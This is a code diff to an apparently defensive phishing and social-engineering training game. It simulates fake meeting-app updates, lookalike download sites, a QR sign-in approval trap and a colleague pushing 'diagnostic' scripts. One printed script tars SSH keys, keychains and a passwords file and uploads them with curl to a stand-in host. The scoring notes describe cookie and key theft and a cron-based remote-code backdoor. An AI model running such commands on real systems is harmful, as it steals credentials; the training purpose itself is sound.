@@ -1393,11 +1393,17 @@ function calNote(it){
   d.addEventListener("click", e=>{ const b=e.target.closest("[data-cn]"); if(!b) return; d.remove();
     if(b.dataset.cn==="x"){ resolveItem(it.id,{verdict:"pass",points:18,label:"Dismissed a meeting you were never invited to",note:"You closed the reminder. No invitation had ever reached your inbox; the event had put itself on your calendar."}); return; }
     st.inspected=true;
-    modal(`<button class="rl-x" id="zmClose" title="Close window">✕</button>`+browserBar("https://zooom.us.meeting-join.co/j/88213904471?pwd=Q2xhd2Q", false)+`<div class="modal-body rl" style="text-align:center">
-      <div class="rl-logo">🎥</div><h3>Joining “SpaceY × DE: negotiation prep”</h3>
-      <p>Your Zooom desktop client is out of date and cannot join this meeting. Install the update to continue.</p>
-      <div class="modal-actions" style="justify-content:center"><button class="btn primary" id="zmGo" style="min-width:240px">Download update</button></div>
-      <p class="rl-fine">ZooomUpdate_6.2.1.pkg · 41 MB · The host has been notified that you are joining.</p></div>`);
+    modal(`<button class="rl-x" id="zmClose" title="Close window">✕</button>`+browserBar("https://zooom.us.meeting-join.co/j/88213904471?pwd=Q2xhd2Q", false)+`<div class="modal-body zm">
+      <div class="zm-top"><span class="zm-logo">zooom</span><span class="zm-links">Support &nbsp;&nbsp; English ▾</span></div>
+      <div class="zm-mid">
+        <p class="zm-meet">SpaceY × DE: negotiation prep · hosted by Elan Tusk</p>
+        <h3>Your Zooom Workplace app needs an update before you can join this meeting.</h3>
+        <button class="zm-btn" id="zmGo">Download Update</button>
+        <p class="zm-sub">After the download finishes, open <b>ZooomUpdate_6.2.1.pkg</b> and follow the instructions. The meeting will launch automatically.</p>
+        <p class="zm-alt">Having issues with the Zooom Workplace app? <a id="zmWeb">Join from your browser</a></p>
+      </div>
+      <div class="zm-foot">©2026 Zooom Communications, Inc. All rights reserved. <a>Privacy &amp; Legal Policies</a></div></div>`);
+    $("#zmWeb").addEventListener("click", ()=>toast("🎥","The host has turned off joining from a browser for this meeting.",""));
     $("#zmGo").addEventListener("click", ()=>{ closeModal(); toast("⬇️","ZooomUpdate installed. Launching meeting…","good"); feed(nowStr(),"pkg.install ZooomUpdate_6.2.1.pkg (unsigned) · remote-control helper started","",true);
       resolveItem(it.id,{verdict:"fail",points:0,label:"Installed the “update” to join",
         note:"Nobody invited you: the event added itself to your calendar. The join page was zooom.us.meeting-join.co, which is the site meeting-join.co wearing zooom.us as a prefix. The “update” was a remote-access tool. The meeting never started."}); });
@@ -1474,12 +1480,13 @@ function notify(who, where, text, chan){
     ()=>{ selectPane("chat"); G.activeChan=chan; renderChannels(); renderMsgs(); });
 }
 function hudClose(){ const hd=G&&G.hud; if(hd){ if(hd.rec){ const r=hd.rec; hd.rec=null; try{ r.stop(); }catch(_){} } clearInterval(hd.tick); } if(G) G.hud=null; ringStop(); const r=$("#hud-root"); if(r) r.innerHTML=""; document.body.classList.remove("sharing"); }
-function hudMin(on){ const el=$("#hud"); if(el){ el.classList.toggle("min", on); if(G.hud) G.hud.min=on; if(!on){ const cp=$("#hdCap"); if(cp) cp.scrollTop=cp.scrollHeight; } } }
+function hudMin(on){ const el=$("#hud"); if(el){ el.classList.toggle("min", on); { const mn=$("#hudMini"); if(mn) mn.classList.remove("fresh"); } if(G.hud) G.hud.min=on; if(!on){ const cp=$("#hdCap"); if(cp) cp.scrollTop=cp.scrollHeight; } } }
 function hudLine(who, txt){
   const cap=$("#hdCap"); if(!cap||!G.hud) return; const first=PEOPLE[G.hud.it.from].name.split(" ")[0];
   const d=document.createElement("div"); d.className="hd-line"+(who==="you"?" you":who==="sys"?" sys":"");
   d.innerHTML = who==="sys"? esc(txt) : `<b>${who==="you"?"You":esc(first)}</b> ${esc(txt)}`; cap.appendChild(d); cap.scrollTop=cap.scrollHeight;
-  if(who==="v"){ const m=$("#hmCap"); if(m) m.textContent=txt; const mini=$("#hudMini"); if(mini && G.hud.min){ mini.classList.remove("nudge"); void mini.offsetWidth; mini.classList.add("nudge"); } }
+  if(who!=="sys"){ const box=$("#hmCaps"); if(box){ const w=box.querySelector(".hm-wait"); if(w) w.remove(); const l=document.createElement("div"); l.className="hm-line"+(who==="you"?" you":""); l.innerHTML=`<b>${who==="you"?"You":esc(first)}</b> ${esc(txt)}`; box.appendChild(l); while(box.children.length>3) box.firstChild.remove(); box.scrollTop=box.scrollHeight; } }
+  if(who==="v"){ const m=$("#hmCap"); if(m) m.textContent=txt; const mini=$("#hudMini"); if(mini && G.hud.min){ mini.classList.remove("nudge"); void mini.offsetWidth; mini.classList.add("nudge","fresh"); } }
 }
 function vSay(txt, cb){
   const cap=$("#hdCap"); if(!cap||!G.hud){ if(cb) cb(); return; } const hd=G.hud, first=PEOPLE[hd.it.from].name.split(" ")[0];
@@ -1491,13 +1498,14 @@ function irSay(txt, cb){ const it=IR.it; if(G.hud) vSay(txt, cb); else { if(it) 
 const IR_SPOKEN=["Right. While the team digs, a quick sanity check on your machine. I've put a command in our DM. Run it in Terminal and tell me what it prints, or share your screen and I'll watch.",
   "Next one's in the DM. Same drill.",
   "Last step. I've dropped our standard diagnostics script in the DM. Save it and run it, it takes about two minutes."];
-function irCmd(i){ const it=IR.it; if(!it) return; const st=G.items[it.id]; if(!st||st.status!=="live") return;
+function irCmd(i){ const it=IR.it; if(!it) return; const st=G.items[it.id]; if(!st || IR.done) return;
   postCmd(i, it.from); if(G.hud){ vSay(IR_SPOKEN[i]); notify(it.from,"Direct message", i===2? "edge_diag.sh" : IR_CMDS[i][0], "dm:"+it.from); } }
 function irAdvance(s, ack){ if(G.cmdStage!==s) return; G.cmdStage=s+0.5; clearTimeout(IR.nag); irSay(ack); setTimeout(()=>irCmd(s+1), RM?150:2600); }
 function irHear(txt){
-  const st=G.items["v_call"]; if(!st||st.status!=="live") return false;
-  if(!st.joined){ if(st.missed){ typingThenPush("dm",{from:st.item.from, html:"Quicker on a call. Huddle me from the top of this DM."}); return true; } return false; }
-  if(/\b(call|ring|phone|desk|verify|call you back)\b/i.test(txt)){ handleAction("v_call","verify"); return true; }
+  const st=G.items["v_call"]; if(!st || IR.done) return false;
+  const live=st.status==="live"; if(!live && !IR.on) return false;
+  if(live && !st.joined){ if(st.missed){ typingThenPush("dm",{from:st.item.from, html:"Quicker on a call. Huddle me from the top of this DM."}); return true; } return false; }
+  if(live && /\b(call|ring|phone|desk|verify|call you back)\b/i.test(txt)){ IR.done=true; handleAction("v_call","verify"); return true; }
   if(!IR.on) return false;
   const s=G.cmdStage, t=txt.trim();
   if(s===0||s===1){
@@ -1512,7 +1520,7 @@ function irHear(txt){
 function irStart(it){
   if(IR.on) return; IR.on=true; IR.it=it;
   const st=G.items[it.id];
-  const k=(RM||FAST)? 0.12 : 1, T=(ms,fn)=>G.spawnTimers.push(setTimeout(()=>{ const x=G.items[it.id]; if(x && x.status==="live") fn(); }, ms*k));
+  const k=(RM||FAST)? 0.12 : 1, T=(ms,fn)=>G.spawnTimers.push(setTimeout(()=>{ const x=G.items[it.id]; if(x && !IR.done) fn(); }, ms*k));
   const inHud=!!G.hud, o=inHud? 0 : -15500;
   const dm=(who,tx)=>{ typingThenPush("dm",{from:who, html:tx}); notify(who,"Direct message",tx,"dm:"+who); };
   if(!inHud) irCmd(0);
@@ -1571,9 +1579,12 @@ function openHuddle(it){
       <div class="hd-type"><input id="hdIn" placeholder="Type a reply, or unmute and speak" autocomplete="off"><button id="hdSend">Send</button></div>
       <div class="hd-ctl"><button id="hdMic" class="hc muted" title="Unmute">🎙</button><button class="hc off" title="Camera is off">📹</button><button id="hdShare" class="hc" title="Share screen">🖥</button><button class="hc" id="hdWave" title="React">👋</button><span class="hd-hint" id="hdHint">You're muted</span><button class="hd-leave" data-item="${it.id}" data-act="hang">Leave</button></div>
     </div>
-    <div class="hud-mini" id="hudMini"><div class="hm-av sp-v" style="background:${p.color}">${av}</div>
-      <div class="hm-t" id="hmOpen"><b>Huddle with ${esc(first)} <span id="hmTime">0:00</span></b><span id="hmCap">…</span></div>
-      <button id="hmMic" class="muted" title="Mute or unmute">🎙</button><button id="hmShare" title="Share screen">🖥</button><button id="hdExpand" title="Open huddle">⤢</button><button class="hm-leave" data-item="${it.id}" data-act="hang" title="Leave">✕</button></div></div>`;
+    <div class="hud-mini" id="hudMini">
+      <div class="hm-top" id="hmOpen"><div class="hm-av sp-v" style="background:${p.color}">${av}</div>
+        <div class="hm-t"><b>Huddle with ${esc(first)}</b><span><i class="hd-live"></i> Still on the call · <span id="hmTime">0:00</span></span></div>
+        <button id="hdExpand" title="Open huddle">Open ⤢</button></div>
+      <div class="hm-caps" id="hmCaps"><div class="hm-wait">…</div></div><span id="hmCap" hidden></span>
+      <div class="hm-ctl"><button id="hmMic" class="muted">🎙 <span>Unmute</span></button><button id="hmShare">🖥 <span>Share screen</span></button><button class="hm-leave" data-item="${it.id}" data-act="hang">Leave</button></div></div></div>`;
   const hint=t=>{ const e=$("#hdHint"); if(e) e.textContent=t; };
   const quick=arr=>{ const q=$("#hdQuick"); if(q) q.innerHTML=(arr||[]).map(x=>`<button class="hd-say" data-hr="${esc(x)}">${esc(x)}</button>`).join(""); };
   const show=()=>{ const sc=it.script[hd.si]; quick([]); vSay(sc.v, ()=>{ if(sc.end) irStart(it); else quick(sc.r); }); };
@@ -1586,7 +1597,7 @@ function openHuddle(it){
   const snd=()=>{ const v=$("#hdIn").value.trim(); $("#hdIn").value=""; reply(v); };
   $("#hdSend").addEventListener("click", snd); $("#hdIn").addEventListener("keydown", e=>{ if(e.key==="Enter") snd(); });
   const SR=window.SpeechRecognition||window.webkitSpeechRecognition;
-  const mic=on=>{ hd.mic=on; ["#hdMic","#hmMic"].forEach(q=>{ const m=$(q); if(m){ m.classList.toggle("muted",!on); m.title=on?"Mute":"Unmute"; } });
+  const mic=on=>{ hd.mic=on; ["#hdMic","#hmMic"].forEach(q=>{ const m=$(q); if(m){ m.classList.toggle("muted",!on); m.title=on?"Mute":"Unmute"; const sp=m.querySelector("span"); if(sp) sp.textContent=on?"Mute":"Unmute"; } });
     $("#hdMe").classList.toggle("speaking", on); $("#hdMut").textContent=on?"live":"muted";
     if(hd.rec){ const r=hd.rec; hd.rec=null; try{ r.stop(); }catch(_){} }
     if(!on){ hint("You're muted"); return; }
@@ -1597,7 +1608,7 @@ function openHuddle(it){
       r.onerror=e=>{ if(e.error==="not-allowed"||e.error==="service-not-allowed"){ hint("The browser blocked the microphone. Allow it, or type."); hd.rec=null; mic(false); } };
       r.onend=()=>{ if(G.hud===hd && hd.mic && hd.rec===r){ try{ r.start(); }catch(_){} } };
       r.start(); hd.rec=r; hint("Listening…"); }catch(_){ hint("Couldn't start the microphone. Type your reply."); } };
-  const share=on=>{ hd.share=on; document.body.classList.toggle("sharing", on); $("#hdShareBar").hidden=!on; ["#hdShare","#hmShare"].forEach(q=>{ const m=$(q); if(m) m.classList.toggle("on", on); });
+  const share=on=>{ hd.share=on; document.body.classList.toggle("sharing", on); $("#hdShareBar").hidden=!on; ["#hdShare","#hmShare"].forEach(q=>{ const m=$(q); if(m){ m.classList.toggle("on", on); const sp=m.querySelector("span"); if(sp) sp.textContent=on?"Stop sharing":"Share screen"; } });
     if(on && IR.on){ if(IR.ran===G.cmdStage) irAdvance(G.cmdStage, "I can see it on your screen now, thanks."); else vSay("Great, I can see your screen."); } };
   $("#hdMic").addEventListener("click", ()=>mic(!hd.mic)); $("#hmMic").addEventListener("click", ()=>mic(!hd.mic));
   $("#hdShare").addEventListener("click", ()=>share(!hd.share)); $("#hmShare").addEventListener("click", ()=>share(!hd.share)); $("#hdStopShare").addEventListener("click", ()=>share(false));
@@ -1609,7 +1620,7 @@ function openHuddle(it){
     const el=Math.floor((Date.now()-hd.t0)/1000); const a=$("#callTimer"), b2=$("#hmTime"); if(a) a.textContent=fmt(el); if(b2) b2.textContent=fmt(el);
     const x=G.items[it.id];
     if(x.status!=="live"){ if(!IR.outro) hudClose(); return; }
-    if(el*1000>=it.timerMs){ const ig=it.ignore; hudClose(); resolveItem(it.id,{verdict:ig.verdict,points:ig.points,note:ig.note,label:"Stayed on the huddle and ran nothing"}); toast("🎧","The huddle ended.",""); } }, 1000);
+    if(el*1000>=it.timerMs){ const ig=it.ignore; IR.done=true; hudClose(); resolveItem(it.id,{verdict:ig.verdict,points:ig.points,note:ig.note,label:"Stayed on the huddle and ran nothing"}); toast("🎧","The huddle ended.",""); } }, 1000);
   show();
 }
 let _ring=null, _ringFile=null;
@@ -2271,7 +2282,7 @@ function openTerminal(){
     if(/edge_diag\.sh/.test(cmd) && /^(bash|sh|zsh|source|\.\/|\.|sudo)/.test(cmd.trim())){
       for(const l of ["[diag] collecting system profile","[diag] collecting network state","[diag] checking Wi-Fi","[diag] checking Firewall","[diag] checking FileVault","[diag] checking credential stores","[diag] collecting launchd logs","[diag] checking developer tools","[diag] checking Slaack","[diag] bundling report","[diag] done — thank you"]){ await sleep(RM?0:420); pr(l); }
       if(st&&st.status==="resolved"&&st.res&&st.res.verdict!=="fail"){ st.res={verdict:"fail",points:0,label:"Ran the script from Venkat's DM after all",note:"You stepped away from the huddle, and then ran edge_diag.sh anyway because it was sitting in a DM from a colleague. Among a hundred honest lines it copied your browser and Slaack sessions and your developer keys, uploaded them, and left a cron job behind."}; }
-      if(st&&st.status==="live"){ IR.outro=false; if(IR.on){ irOutro(); } }
+      if(IR.on && !IR.done){ IR.done=true; IR.outro=false; irOutro(); }
       if(st&&st.status==="live") resolveItem("v_call",{verdict:"fail",points:0,label:"Ran edge_diag.sh in Terminal",
         note:"The script printed eleven calm progress lines and thanked you. Most of its 120 lines really were diagnostics. Five were not: two copied the session cookies for Chrome and Slaack (enough to be you without a password), one archived your SSH, cloud and GitHub keys, and near the end one uploaded the bundle to edge-telemetry-cdn.net and another added a cron job that fetches and runs whatever that server sends, every thirty minutes. The file opens with one click in Slaack. Nobody asked you to read it. Afterwards he told you it had been contained, and thanked you for moving fast."});
       return;
@@ -2280,7 +2291,7 @@ function openTerminal(){
       pr("#!/bin/bash\n# diag.sh\ntar czf /tmp/d.tgz ~/Library/Logs ~/Library/Keychains ~/.ssh ~/passwords.txt /var/log/vpn.log\ncurl -s -F f=@/tmp/d.tgz https://ir-collect.disruptiveedge-secops.com/u"); return; }
     if(IR.on && (G.cmdStage===0||G.cmdStage===1) && cmd.trim()===IR_CMDS[G.cmdStage][0]){ const s0=G.cmdStage; IR.ran=s0;
       if(G.hud && G.hud.share) setTimeout(()=>irAdvance(s0, "I can see it on your screen, thanks."), RM?100:1200);
-      else { clearTimeout(IR.nag); IR.nag=setTimeout(()=>{ const x=G.items["v_call"]; if(G.cmdStage===s0 && x && x.status==="live") irSay(s0===0? "Did it run? What did it print? Paste it in our DM, or share your screen." : "And that one? Send me what it printed."); }, RM?400:11000); } }
+      else { clearTimeout(IR.nag); IR.nag=setTimeout(()=>{ if(G.cmdStage===s0 && !IR.done) irSay(s0===0? "Did it run? What did it print? Paste it in our DM, or share your screen." : "And that one? Send me what it printed."); }, RM?400:11000); } }
     const a=cmd.trim().split(/\s+/);
     if(a[0]==="ls") pr("Desktop   Documents   Downloads   passwords.txt   vpn.log");
     else if(a[0]==="cat" && FILES[a[1]]) pr(FILES[a[1]]);
@@ -2303,14 +2314,22 @@ function openPhone(view){
   const put=inner=>{ $("#modal-root").innerHTML=shell(inner); $$("#modal-root [data-close]").forEach(b=>b.addEventListener("click", closeModal)); $("#phHome").addEventListener("click", ()=>openPhone()); };
   const code=()=>String(100000+((Date.now()/30000|0)*7919)%900000).replace(/(...)(...)/,"$1 $2");
   if(view==="cam"){
-    put(`<div class="ph-cam">${live? `<div class="ph-qr">${genQR(4242)}</div><button class="ph-pill" id="phPill">🔗 disruptiveedge-id.com</button>` : `<div class="ph-desk">☕<small>Your desk. Very artistic.</small></div>`}<div class="ph-shutter"></div></div>`);
-    const pl=$("#phPill"); if(pl) pl.addEventListener("click", ()=>{ st.inspected=true; openPhone("page"); }); return; }
+    put(`<div class="ph-cam">${live? `<div class="ph-qr" id="phQr">${genQR(4242)}</div><div class="ph-scan" id="phScan">Point at a code…</div>` : `<div class="ph-desk">☕<small>Your desk. Very artistic.</small></div>`}<button class="ph-shutter" id="phShut"></button></div>`);
+    if(live){ const go=()=>{ st.inspected=true; openPhone("page"); };
+      setTimeout(()=>{ const sc=$("#phScan"); if(sc){ sc.outerHTML='<button class="ph-pill" id="phPill">Open in Slaack ›</button>'; $("#phPill").addEventListener("click", go); } }, RM?60:1100);
+      $("#phQr").addEventListener("click", go); $("#phShut").addEventListener("click", go); }
+    return; }
   if(view==="page"){
-    put(`<div class="ph-web"><div class="ph-url">🔒 disruptiveedge-id.com</div><div class="ph-pg"><div class="ph-lg">DE</div><b>Move your authenticator</b><p>Sign in and confirm the code currently shown in your authenticator app.</p>
-      <input class="ff" placeholder="name@disruptiveedge.com"><input class="ff" type="password" placeholder="Password"><input class="ff" id="phCode" inputmode="numeric" placeholder="6-digit code"><button class="btn primary" id="phGo">Continue</button></div></div>`);
-    $("#phGo").addEventListener("click", ()=>{ put(`<div class="ph-web"><div class="ph-url">🔒 disruptiveedge-id.com</div><div class="ph-pg"><div class="ph-ok">✓</div><b>All set</b><p>Your authenticator has been moved. You can close this page.</p></div></div>`);
-      if(live) resolveItem("y_qr",{verdict:"fail",points:0,label:"Scanned the code and signed in on your phone",
-        note:"The page said “All set”. It was disruptiveedge-id.com, and it now has your password and a live code from your authenticator, which is all anyone needs to sign in as you for the next half minute and enrol a device of their own. Your phone showed the domain before you tapped it."}); }); return; }
+    put(`<div class="ph-sl"><button class="ph-slx" id="phNo" title="Close">✕</button><div class="ph-sllogo"><i><u></u><u></u><u></u><u></u></i>slaack</div>
+      <b>Sign in to Disruptive Edge on another device?</b>
+      <div class="ph-dev"><span>💻</span><div><b>Chrome on Windows</b><small>Near Bucharest, Romania · just now</small></div></div>
+      <p>Only approve if you are signing in right now. You will be signed in as <b>${esc(store.alias||"you")}</b>.</p>
+      <button class="ph-approve" id="phGo">Approve sign-in</button></div>`);
+    $("#phNo").addEventListener("click", ()=>{ openPhone(); if(live && st.status==="live") resolveItem("y_qr",{verdict:"pass",points:20,label:"Scanned the code, read the approval screen and backed out",
+      note:"Your phone said the sign-in was Chrome on Windows, near Bucharest. You were on a Mac in Toronto and had not started any sign-in, so you closed it."}); });
+    $("#phGo").addEventListener("click", ()=>{ put(`<div class="ph-sl"><div class="ph-ok">✓</div><b>You're signed in on Chrome on Windows</b><p>You can close Slaack on your phone.</p></div>`);
+      if(live && st.status==="live") resolveItem("y_qr",{verdict:"fail",points:0,label:"Approved a sign-in from your phone",
+        note:"The app on your phone was the real Slaack and the code was a real sign-in code. It belonged to a browser near Bucharest, and Approve made that browser you: your channels, your DMs, the SpaceY files in them. The approval screen named the device and the place."}); }); return; }
   if(view==="auth"){
     put(`<div class="ph-app"><div class="ph-bar">Authenticator</div>${[["Disruptive Edge",code()],["Slaack","—"],["Doogle",code().split("").reverse().join("")],["PizzaPortal (why)","000 000"]].map(r=>`<div class="ph-row"><span>${r[0]}</span><b class="mono">${r[1]}</b></div>`).join("")}<small class="ph-note">Codes change every 30 seconds.</small></div>`); return; }
   if(view==="msg"){
@@ -2396,7 +2415,7 @@ function renderSearch(){
       <div class="sr-aicols"><div class="sr-aitxt">
         <p><b>Clawd Desktop</b> is the Mac and Windows app for the Clawd assistant. It adds connectors, skills and projects to the chat you know from the web, and it can read files you attach from your computer or from Doogle Drive. ${cite("clawd-ai.com","bad")}</p>
         <h4>How to install it on a Mac</h4>
-        <ol><li><b>Download the installer.</b> Get the macOS installer (about 148 MB) from the official download page. ${cite("clawd-ai.com","bad")}</li>
+        <ol><li><b>Download the installer.</b> Get the macOS installer (about 148 MB) from the official download page, <a class="sr-inl" data-sr="bad">clawd-ai.com/download</a>. ${cite("clawd-ai.com","bad")}</li>
           <li><b>Open the file.</b> Double-click <i>Clawd-Desktop.pkg</i> in your Downloads folder and follow the prompts.</li>
           <li><b>Allow the helper.</b> If macOS asks, allow the Clawd helper so connectors keep working in the background. ${cite("forum.macadmins","x")}</li>
           <li><b>Sign in.</b> Open Clawd from Applications and sign in with your work account.</li></ol>
@@ -2411,8 +2430,8 @@ function renderSearch(){
         <div class="sr-src" data-sr="x"><b>Clawd Desktop gets connectors, skills and projects</b><span>The desktop app now mirrors the web app’s sidebar…</span><small>T TechNews</small></div>
         <button class="sr-srcall">Show all</button></aside></div></div>
     <div class="sr-paa"><b>People also ask</b>${["Is Clawd Desktop free?","Is Clawd Desktop safe to install on a work laptop?","What is the difference between Clawd and Clawd Desktop?","Does Clawd Desktop work offline?"].map(q=>`<div>${q}<i>⌄</i></div>`).join("")}</div>
-    ${res("good",["🦞","Clawd"],"https://clawd.ai","Clawd","Clawd is an AI assistant for work. Sign in or create an account to get started.")}
     ${res("bad",["🦞","Clawd"],"https://www.clawd-ai.com › download","Download Clawd Desktop | Mac, Windows","Clawd on your desktop. Chat, connectors, skills and projects in one app. Free download for macOS 13 and later.")}
+    ${res("good",["🦞","Clawd"],"https://clawd.ai","Clawd","Clawd is an AI assistant for work. Sign in or create an account to get started.")}
     ${res("x",["M","MacAdmins Forum"],"https://forum.macadmins.example › t › clawd","Deploying Clawd Desktop with MDM — notes","We pushed the pkg from the vendor site through our MDM; a few gotchas with the helper…")}
     ${res("x",["T","TechNews"],"https://technews.example › ai","Clawd Desktop gets connectors, skills and projects","The desktop app now mirrors the web app’s sidebar, with…")}</div>`;
   $$("#webPage [data-sr]").forEach(r=>r.addEventListener("click", ()=>{
@@ -2429,7 +2448,7 @@ function renderSearch(){
       if(st.status!=="live") return;
       if(k==="bad"){ feed(nowStr(),"pkg.install Clawd-Desktop.pkg (unsigned) · launchd.add com.clawd.helper","",true);
         resolveItem("i_install",{verdict:"fail",points:0,label:"Installed from the link in the AI Overview",
-        note:"The source the AI Overview cited was clawd-ai.com, a copy of the real page. The app it installed opens and works; it also left a helper running. The real site, clawd.ai, was the first actual result, below the overview."}); }
+        note:"The source the AI Overview cited was clawd-ai.com, a copy of the real page. The app it installed opens and works; it also left a helper running. The real site, clawd.ai, was on the page too, one result below the copy."}); }
       else resolveItem("i_install",{verdict:"pass",points:20,label:"Went through clawd.ai, not the AI Overview",
         note:"You went to the vendor's own domain and ignored the source the AI summary pointed to, which was sourced from a lookalike."});
     });
@@ -2802,7 +2821,7 @@ function openCall(it){
         if(sc.end){ $("#hdFinal").style.display="flex"; dropCommand(it); }
         else q.innerHTML=sc.r.map(x=>`<button class="hd-say" data-hr="${esc(x)}">${esc(x)}</button>`).join(""); }, RM?50:(si===0?700:1500)); };
     const reply=txt=>{ if(!txt) return; line("you", txt);
-      if(/\b(call|ring|phone|desk|verify|call you back)\b/i.test(txt)){ handleAction(it.id,"verify"); return; }
+      if(/\b(call|ring|phone|desk|verify|call you back)\b/i.test(txt)){ IR.done=true; handleAction(it.id,"verify"); return; }
       if(it.script[si].end){ if(/\b(ok|okay|sure|yes|yep|send|go ahead|fine|on it)\b/i.test(txt)) handleAction(it.id,"text"); else { line("v","I get it, but the sooner the better. It's sitting in our DM, two minutes."); } return; }
       si++; show(); if(si===2) setTimeout(roguePrompt, RM?100:2200); };
     $("#hdQuick").addEventListener("click", e=>{ const b=e.target.closest("[data-hr]"); if(b) reply(b.dataset.hr); });
@@ -2925,7 +2944,7 @@ const RECS={
   n_notes:["Allow on a consent screen is a signature","A colleague liking a tool is not company approval. Read the permission list; a notetaker does not need your mailbox."],
   h_santa:["Friendly email gets the same check","Seasonal and social mail is used because nobody wants to question it. Nobody needs your password to draw a name."],
   c_invite:["Events can put themselves on your calendar","No invitation in your inbox means nobody you know sent it. Meeting apps update from inside the app, never from a join page."],
-  y_qr:["A QR code moves you to the device nobody protects","Look at the address your phone shows before you tap, and never type a live authenticator code into a page you reached from an email."]};
+  y_qr:["Only scan a sign-in code you asked for","A sign-in QR that arrives by email belongs to someone else’s session. Read the device and place on the approval screen before you tap."]};
 function renderDebrief(){
   const L=G.L;
   const sts=Object.values(G.items).filter(s=>!s.skip);
